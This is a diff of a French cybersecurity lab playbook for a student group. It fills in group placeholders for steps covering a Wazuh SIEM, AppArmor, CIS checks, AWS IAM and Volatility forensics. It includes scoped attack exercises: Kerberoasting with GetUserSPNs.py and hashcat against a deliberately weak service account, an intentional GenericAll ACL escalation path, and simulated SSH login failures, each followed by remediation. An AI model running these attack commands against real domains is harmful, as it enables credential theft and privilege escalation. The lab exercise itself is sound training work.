@@ -34,7 +34,7 @@ tags: [zals, playbook, challenges]
 ### 1. Installer Wazuh tout-en-un sur atl-siem
 
 ```bash
-# [atl-siem-{{GRPnn}}] root — 4 Go de RAM, 50 Go de disque
+# [atl-siem-GRP04] root — 4 Go de RAM, 50 Go de disque
 curl -sO https://packages.wazuh.com/4.x/wazuh-install.sh       # ⚠ vérifier la version courante sur documentation.wazuh.com
 bash wazuh-install.sh -a
 #   → à la fin : identifiants admin du dashboard → <VAULT:wazuh/admin> (puis effacer le fichier wazuh-install-files.tar)
@@ -94,7 +94,7 @@ Sur atl-db, ajouter la collecte des journaux PostgreSQL dans `/var/ossec/etc/oss
 
 ```powershell
 # [atl-dc] — MSI agent Windows téléchargé depuis documentation.wazuh.com
-msiexec.exe /i wazuh-agent.msi /q WAZUH_MANAGER="10.100.0.3" WAZUH_AGENT_NAME="atl-dc-{{GRPnn}}"
+msiexec.exe /i wazuh-agent.msi /q WAZUH_MANAGER="10.100.0.3" WAZUH_AGENT_NAME="atl-dc-GRP04"
 NET START WazuhSvc
 ```
 
@@ -135,7 +135,7 @@ Toutes les VM synchronisent leur heure sur OPNsense (P1 §5.1). Vérifier sur ch
 L'authentification par mot de passe étant désactivée, les échecs sont générés avec des **utilisateurs inexistants** (journalisés `Invalid user`, groupe `authentication_failed`), puis un succès par clé, depuis la même source (atl-admin, seule autorisée en SSH : on simule un attaquant ayant pris la main sur le poste d'administration).
 
 ```bash
-# [atl-admin-{{GRPnn}}] en tant que zakaria.{{nom}}
+# [atl-admin-GRP04] en tant que zakaria.{{nom}}
 for u in admin root test oracle postgres; do ssh -o BatchMode=yes -o ConnectTimeout=5 $u@10.100.0.66 true; done
 ssh zakaria.{{nom}}@10.100.0.66 hostname
 ```
@@ -144,15 +144,15 @@ Dashboard Wazuh → `Threat Hunting` (ou `Security events`) → filtre `rule.id:
 
 > [!example] 📸 CAPTURE `P1-C1-01` — Agents connectés
 > **Quoi :** liste des agents `Active` (dashboard ou `agent_control -l`) + `ss -tlnp` du manager.
-> **Fichier :** `evidence/P1/P1-C1-01_atl-siem-{{GRPnn}}_AAAAMMJJ_louki.png`
+> **Fichier :** `evidence/P1/P1-C1-01_atl-siem-GRP04_AAAAMMJJ_louki.png`
 
 > [!example] 📸 CAPTURE `P1-C1-02` — Journaux multi-sources
 > **Quoi :** dashboard avec des événements des sources : dc, web, db, OPNsense (filter) et Suricata.
-> **Fichier :** `evidence/P1/P1-C1-02_atl-siem-{{GRPnn}}_AAAAMMJJ_louki.png`
+> **Fichier :** `evidence/P1/P1-C1-02_atl-siem-GRP04_AAAAMMJJ_louki.png`
 
 > [!example] 📸 CAPTURE `P1-C1-03` — Alerte de corrélation (preuve exigée)
 > **Quoi :** le terminal de atl-admin (5 échecs + 1 succès) et l'alerte 100200 dans Wazuh, mêmes horodatages.
-> **Fichier :** `evidence/P1/P1-C1-03_atl-siem-{{GRPnn}}_AAAAMMJJ_louki.png`
+> **Fichier :** `evidence/P1/P1-C1-03_atl-siem-GRP04_AAAAMMJJ_louki.png`
 
 > [!success] 💾 COMMIT
 > **Branche :** `feat/louki/p1-c1-siem` · **Fichiers :** `siem/wazuh/local_rules.xml`, `siem/wazuh/ossec-remote.xml`, `siem/wazuh/agent-localfile-db.xml`, `siem/wazuh/README.md` (installation, sources, test), preuves · **Message :** `feat(p1-c1): Wazuh, collecte de toutes les VM et regle de correlation 100200`
@@ -177,7 +177,7 @@ Les trois politiques sont rédigées dans [Dossier-architecture — §27. Politi
 ## C3 — AppArmor en mode enforce sur le serveur web (P2-C1)
 
 ```bash
-# [atl-web-{{GRPnn}}] root
+# [atl-web-GRP04] root
 apt install -y apparmor-utils
 aa-status | head -5
 ```
@@ -248,11 +248,11 @@ rm /etc/nginx/sites-enabled/zz-test-apparmor.conf /opt/atlasapp/secret-test.txt 
 
 > [!example] 📸 CAPTURE `P2-C1-01` — aa-status
 > **Quoi :** `aa-status` montrant `/usr/sbin/nginx` en enforce.
-> **Fichier :** `evidence/P2/P2-C1-01_atl-web-{{GRPnn}}_AAAAMMJJ_zakaria.png`
+> **Fichier :** `evidence/P2/P2-C1-01_atl-web-GRP04_AAAAMMJJ_zakaria.png`
 
 > [!example] 📸 CAPTURE `P2-C1-02` — Blocage journalisé (preuve exigée)
 > **Quoi :** le code 403 et la ligne `apparmor="DENIED"` (opération, fichier, profil).
-> **Fichier :** `evidence/P2/P2-C1-02_atl-web-{{GRPnn}}_AAAAMMJJ_zakaria.png`
+> **Fichier :** `evidence/P2/P2-C1-02_atl-web-GRP04_AAAAMMJJ_zakaria.png`
 
 > [!success] 💾 COMMIT
 > **Branche :** `feat/zakaria/p2-c1-apparmor` · **Fichiers :** `systems/apparmor/usr.sbin.nginx`, `systems/apparmor/README.md` · **Message :** `feat(p2-c1): profil AppArmor nginx en enforce et test de blocage`
@@ -306,7 +306,7 @@ Script de collecte (`systems/cis/check.sh`) : exécuter toutes les commandes de 
 
 > [!example] 📸 CAPTURE `P2-C2-01` — Résultats SCA Wazuh
 > **Quoi :** page `Configuration Assessment` de chaque agent Linux (pourcentage de conformité CIS).
-> **Fichier :** `evidence/P2/P2-C2-01_atl-siem-{{GRPnn}}_AAAAMMJJ_zakaria.png`
+> **Fichier :** `evidence/P2/P2-C2-01_atl-siem-GRP04_AAAAMMJJ_zakaria.png`
 
 > [!success] 💾 COMMIT
 > **Message :** `docs(p2-c2): 24 controles CIS L1 verifies par VM (conforme/corrige/N/A)`
@@ -329,7 +329,7 @@ sed -i 's/^MASKING=.*/MASKING=on/' /etc/atlasapp/env && systemctl restart atlasa
 Vérifier aussi qu'aucune réponse ne contient la valeur complète : `curl -s -b cookie.txt https://www…/clients | grep -c "TEST-4970"` → `0` après masquage.
 
 > [!example] 📸 CAPTURE `P3-C1-01` et `P3-C1-02` — Avant / après
-> **Fichier :** `evidence/P3/P3-C1-0<1|2>_atl-cli-{{GRPnn}}_AAAAMMJJ_zakaria.png`
+> **Fichier :** `evidence/P3/P3-C1-0<1|2>_atl-cli-GRP04_AAAAMMJJ_zakaria.png`
 
 ---
 
@@ -358,33 +358,33 @@ Compte rendu `data/luks/exercice-perte-cle.md` : date, participants, chronologie
 
 > [!example] 📸 CAPTURE `P3-C2-01` à `P3-C2-03`
 > **Quoi :** slots avant/après destruction, console de démarrage (refus puis succès avec la clé de secours), nouvelle clé ajoutée et données intactes.
-> **Fichier :** `evidence/P3/P3-C2-0<n>_atl-db-{{GRPnn}}_AAAAMMJJ_zakaria.png`
+> **Fichier :** `evidence/P3/P3-C2-0<n>_atl-db-GRP04_AAAAMMJJ_zakaria.png`
 
 ---
 
 ## C7 — Kerberoasting puis remédiation (P5-C1)
 
 > [!important] Périmètre
-> Attaque menée uniquement contre `{{grpnn}}.atlaslog.local`, depuis `atl-admin` (seule machine autorisée à joindre le DC sur 88/389, flux F04).
+> Attaque menée uniquement contre `grp04.atlaslog.local`, depuis `atl-admin` (seule machine autorisée à joindre le DC sur 88/389, flux F04).
 
 ### 1. Compte de service volontairement faible (Soufiane)
 
 ```powershell
 # [atl-dc] — mot de passe faible mais conforme à la GPO (12 caractères, complexité)
-New-ADUser -Name "svc-sql" -SamAccountName "svc-sql" -Path "OU=Comptes-Service,OU=ZALS,DC={{grpnn}},DC=atlaslog,DC=local" `
+New-ADUser -Name "svc-sql" -SamAccountName "svc-sql" -Path "OU=Comptes-Service,OU=ZALS,DC=grp04,DC=atlaslog,DC=local" `
   -AccountPassword (ConvertTo-SecureString "Atlaslog2026!" -AsPlainText -Force) -Enabled $true -PasswordNeverExpires $true
-setspn -S MSSQLSvc/atl-db-{{GRPnn}}.{{grpnn}}.atlaslog.local:1433 {{GRPnn}}\svc-sql
-setspn -L {{GRPnn}}\svc-sql
+setspn -S MSSQLSvc/atl-db-GRP04.grp04.atlaslog.local:1433 GRP04\svc-sql
+setspn -L GRP04\svc-sql
 ```
 
 ### 2. Attaque (Anouar, depuis atl-admin)
 
 ```bash
-# [atl-admin-{{GRPnn}}] en tant que anouar.{{nom}}
+# [atl-admin-GRP04] en tant que anouar.{{nom}}
 sudo apt install -y pipx hashcat pocl-opencl-icd && pipx install impacket && pipx ensurepath
 # liste de mots de passe « faibles » courants de l'entreprise (simulée)
 printf "Atlaslog2025!\nAtlaslog2026!\nPrintemps2026!\nBienvenue123!\n" > ~/wordlist-zals.txt
-GetUserSPNs.py {{grpnn}}.atlaslog.local/anouar.{{nom}} -dc-ip 10.100.0.34 -request -outputfile ~/kerberoast.hash
+GetUserSPNs.py grp04.atlaslog.local/anouar.{{nom}} -dc-ip 10.100.0.34 -request -outputfile ~/kerberoast.hash
 #   (mot de passe du compte quotidien d'Anouar : un simple utilisateur du domaine suffit)
 head -c 120 ~/kerberoast.hash ; echo
 grep -o '^\$krb5tgs\$[0-9]*' ~/kerberoast.hash      # 23 = RC4 (mode hashcat 13100), 18 = AES256 (mode 19700)
@@ -411,7 +411,7 @@ Remove-Variable pwd
 
 ```bash
 # [atl-admin] — même procédure
-GetUserSPNs.py {{grpnn}}.atlaslog.local/anouar.{{nom}} -dc-ip 10.100.0.34 -request -outputfile ~/kerberoast-apres.hash
+GetUserSPNs.py grp04.atlaslog.local/anouar.{{nom}} -dc-ip 10.100.0.34 -request -outputfile ~/kerberoast-apres.hash
 hashcat -m 19700 -a 0 ~/kerberoast-apres.hash ~/wordlist-zals.txt --force     # ticket désormais AES256 ($krb5tgs$18$)
 hashcat -m 19700 --show ~/kerberoast-apres.hash
 #   attendu : Status « Exhausted », aucun mot de passe retrouvé
@@ -420,11 +420,11 @@ shred -u ~/kerberoast*.hash ~/wordlist-zals.txt
 
 > [!example] 📸 CAPTURE `P5-C1-01` — Attaque réussie (preuve exigée)
 > **Quoi :** `GetUserSPNs.py` (SPN trouvé, ticket obtenu ; hachage tronqué) et `hashcat --show` affichant le mot de passe (à flouter dans le rapport après la première capture).
-> **Fichier :** `evidence/P5/P5-C1-01_atl-admin-{{GRPnn}}_AAAAMMJJ_anouar.png`
+> **Fichier :** `evidence/P5/P5-C1-01_atl-admin-GRP04_AAAAMMJJ_anouar.png`
 
 > [!example] 📸 CAPTURE `P5-C1-02` — Échec après remédiation (preuve exigée)
 > **Quoi :** `Get-ADUser svc-sql -Properties KerberosEncryptionType,PasswordLastSet` + `hashcat` : statut « Exhausted », 0 mot de passe retrouvé.
-> **Fichier :** `evidence/P5/P5-C1-02_atl-admin-{{GRPnn}}_AAAAMMJJ_anouar.png`
+> **Fichier :** `evidence/P5/P5-C1-02_atl-admin-GRP04_AAAAMMJJ_anouar.png`
 
 > [!success] 💾 COMMIT
 > **Branche :** `test/soufiane/p5-c1-kerberoasting` · **Fichiers :** `identity/kerberoasting/README.md` (procédure, résultats, remédiation), captures · **Message :** `test(p5-c1): kerberoasting reussi puis bloque (mot de passe 30 car. + AES)`
@@ -438,10 +438,10 @@ shred -u ~/kerberoast*.hash ~/wordlist-zals.txt
 
 ```powershell
 # [atl-dc] — erreur de délégation volontaire, typique d'une PME
-New-ADGroup -Name "GG-Helpdesk" -GroupScope Global -Path "OU=Groupes,OU=ZALS,DC={{grpnn}},DC=atlaslog,DC=local"
+New-ADGroup -Name "GG-Helpdesk" -GroupScope Global -Path "OU=Groupes,OU=ZALS,DC=grp04,DC=atlaslog,DC=local"
 Add-ADGroupMember "GG-Helpdesk" -Members "zakaria.{{nom}}"
 # le Helpdesk reçoit "Contrôle total" sur l'OU Tier0-Admins (donc sur adm.soufiane, membre de Domain Admins)
-dsacls "OU=Tier0-Admins,OU=ZALS,DC={{grpnn}},DC=atlaslog,DC=local" /I:T /G "{{GRPnn}}\GG-Helpdesk:GA"
+dsacls "OU=Tier0-Admins,OU=ZALS,DC=grp04,DC=atlaslog,DC=local" /I:T /G "GRP04\GG-Helpdesk:GA"
 ```
 
 Chemin attendu : `zakaria.{{nom}}` → MemberOf `GG-Helpdesk` → GenericAll sur `adm.soufiane` → MemberOf `Domain Admins`.
@@ -462,7 +462,7 @@ Requêtes à capturer : « Shortest paths to Domain Admins », « Find principal
 ### 4. Remédiation et collecte « après »
 
 ```powershell
-dsacls "OU=Tier0-Admins,OU=ZALS,DC={{grpnn}},DC=atlaslog,DC=local" /R "{{GRPnn}}\GG-Helpdesk"
+dsacls "OU=Tier0-Admins,OU=ZALS,DC=grp04,DC=atlaslog,DC=local" /R "GRP04\GG-Helpdesk"
 Remove-ADGroupMember "GG-Helpdesk" -Members "zakaria.{{nom}}" -Confirm:$false
 # Protéger l'OU Tier 0 : bloquer l'héritage des délégations
 .\SharpHound.exe -c All --zipfilename apres-$(Get-Date -f yyyyMMdd).zip
@@ -481,7 +481,7 @@ Remove-ADGroupMember "GG-Helpdesk" -Members "zakaria.{{nom}}" -Confirm:$false
 |---|---|---|
 | Aucun accès root utilisé | root avec MFA, aucune clé ; rapport d'identification | `aws iam generate-credential-report` puis `get-credential-report` (colonne `password_last_used` du root ancienne, `access_key_1_active=false`) |
 | MFA sur tous les comptes | utilisateurs nominatifs des 4 membres, MFA obligatoire, politique `DenyAllWithoutMFA` | colonne `mfa_active=true` pour chaque humain |
-| Rôles en moindre privilège | `role-admin-{{grpnn}}` (administration, MFA), `role-audit-{{grpnn}}` (`SecurityAudit` + `ViewOnlyAccess`, pour Prowler), `svc-backup` limité à `restic/` | captures IAM |
+| Rôles en moindre privilège | `role-admin-grp04` (administration, MFA), `role-audit-grp04` (`SecurityAudit` + `ViewOnlyAccess`, pour Prowler), `svc-backup` limité à `restic/` | captures IAM |
 | Aucune clé en dur dans le code ou le dépôt | gitleaks sur tout l'historique | sortie `gitleaks git` |
 
 ```bash
@@ -555,12 +555,12 @@ def db():
 systemctl show atlasapp -p LoadCredentialEncrypted
 grep -c DB_PASSWORD /etc/atlasapp/env                   # 0
 strings /etc/atlasapp/db_password.cred | head -3        # contenu chiffré
-curl -sk https://127.0.0.1:8443/ -H "Host: www.{{grpnn}}.atlaslog.local" | head -2   # l'application fonctionne
+curl -sk https://127.0.0.1:8443/ -H "Host: www.grp04.atlaslog.local" | head -2   # l'application fonctionne
 ```
 
 ### Côté cloud (Anouar)
 
-Le mot de passe restic et la clé `svc-backup` sont rangés dans **AWS Secrets Manager** (`atlaslog/{{grpnn}}/restic`) comme copie de référence pour la reprise après sinistre (récupérable uniquement par un humain avec MFA). ⚠ Coût : Secrets Manager est payant au-delà de la période d'essai ; alternative gratuite : **SSM Parameter Store**, type `SecureString`.
+Le mot de passe restic et la clé `svc-backup` sont rangés dans **AWS Secrets Manager** (`atlaslog/grp04/restic`) comme copie de référence pour la reprise après sinistre (récupérable uniquement par un humain avec MFA). ⚠ Coût : Secrets Manager est payant au-delà de la période d'essai ; alternative gratuite : **SSM Parameter Store**, type `SecureString`.
 
 ```bash
 # [AWS CloudShell]
@@ -623,9 +623,9 @@ Les constats non corrigeables (ex. service payant) sont **justifiés** dans le r
 ```powershell
 # [atl-dc] en tant que adm.soufiane.{{nom}}
 New-Item -ItemType Directory C:\Temp -Force | Out-Null
-Set-Content C:\Temp\ZALS-{{GRPnn}}-artefact.txt "Artefact forensique ZALS {{GRPnn}} - $(Get-Date -f o)"
-Start-Process notepad.exe C:\Temp\ZALS-{{GRPnn}}-artefact.txt
-Start-Process powershell.exe -ArgumentList '-NoProfile -Command "$flag=''ZALS-FLAG-{{GRPnn}}''; Start-Sleep 3600"'
+Set-Content C:\Temp\ZALS-GRP04-artefact.txt "Artefact forensique ZALS GRP04 - $(Get-Date -f o)"
+Start-Process notepad.exe C:\Temp\ZALS-GRP04-artefact.txt
+Start-Process powershell.exe -ArgumentList '-NoProfile -Command "$flag=''ZALS-FLAG-GRP04''; Start-Sleep 3600"'
 Get-Process notepad, powershell | Select-Object Id, ProcessName, StartTime
 ```
 
@@ -644,13 +644,13 @@ Get-Process notepad, powershell | Select-Object Id, ProcessName, StartTime
 python3 -m venv ~/vol3 && ~/vol3/bin/pip install volatility3
 cd /chemin/dump && sha256sum atl-dc*.vmem            # doit correspondre à l'empreinte notée
 V=~/vol3/bin/vol
-$V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.info                              # version de Windows, heure du dump
-$V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.pslist  | tee pslist.txt          # liste des processus (preuve exigée)
-$V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.pstree  | tee pstree.txt
-$V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.cmdline | tee cmdline.txt
+$V -f atl-dc-GRP04-Snapshot1.vmem windows.info                              # version de Windows, heure du dump
+$V -f atl-dc-GRP04-Snapshot1.vmem windows.pslist  | tee pslist.txt          # liste des processus (preuve exigée)
+$V -f atl-dc-GRP04-Snapshot1.vmem windows.pstree  | tee pstree.txt
+$V -f atl-dc-GRP04-Snapshot1.vmem windows.cmdline | tee cmdline.txt
 grep -i "ZALS" cmdline.txt                                                      # artefact : notepad + powershell avec ZALS-FLAG
-$V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.netscan | tee netscan.txt        # connexions (ex. 10.100.0.4:3389, 1514 vers le SIEM)
-$V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.filescan | grep -i "ZALS-{{GRPnn}}-artefact"
+$V -f atl-dc-GRP04-Snapshot1.vmem windows.netscan | tee netscan.txt        # connexions (ex. 10.100.0.4:3389, 1514 vers le SIEM)
+$V -f atl-dc-GRP04-Snapshot1.vmem windows.filescan | grep -i "ZALS-GRP04-artefact"
 ```
 
 > [!note] Symboles Windows
@@ -663,7 +663,7 @@ $V -f atl-dc-{{GRPnn}}-Snapshot1.vmem windows.filescan | grep -i "ZALS-{{GRPnn}}
 | Contexte | VM, date, méthode d'acquisition, empreinte SHA-256, chaîne de garde |
 | Outils | Volatility 3 (version), plugins utilisés |
 | Commandes et résultats | une sous-section par plugin, extrait de sortie |
-| Artefact retrouvé | PID, nom, ligne de commande contenant `ZALS-FLAG-{{GRPnn}}`, fichier ouvert |
+| Artefact retrouvé | PID, nom, ligne de commande contenant `ZALS-FLAG-GRP04`, fichier ouvert |
 | Interprétation | ce que révèle chaque résultat (processus légitimes, processus suspect, connexions) |
 | Limites | ce qu'un dump ne montre pas ; sensibilité du fichier (secrets en mémoire) |
 | Destruction | date de suppression sécurisée du dump et du snapshot |
